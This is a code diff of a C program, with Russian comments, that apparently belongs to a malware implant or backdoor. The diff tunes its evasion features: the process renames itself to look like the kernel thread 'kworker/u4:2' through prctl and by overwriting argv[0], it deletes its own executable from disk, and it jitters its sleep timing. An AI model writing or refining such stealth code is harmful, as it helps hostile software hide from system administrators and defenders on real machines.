@@ -22,13 +22,13 @@ static void sleep_jitter(int base_time) {
 
 static void mask_process_name(char* argv0) {
     //замена имени в ядре, видно в top
-    prctl(PR_SET_NAME, "[kworker/0:1]", 0, 0, 0);
+    prctl(PR_SET_NAME, "kworker/u4:2", 0, 0, 0);
 
     //замена аргумента программы
     int len = strlen(argv0);
     if (len > 0) {
         memset(argv0, 0, len);
-        strncpy(argv0, "[kworker/0:1]", len);
+        strncpy(argv0, "[kworker/u4:2]", len);
     }
 }
 
@@ -77,9 +77,9 @@ static void self_delete() {
 }
 
 int main(int argc, char* argv[]) {
-    mask_process_name(argv[0]); //маскировка имени процесса
-    
     self_delete(); //для удаления исполняемого файла
+
+    mask_process_name(argv[0]); //маскировка имени процесса 
 
     srand(time(NULL)); //привязка генератора ко времени для дрожания
 
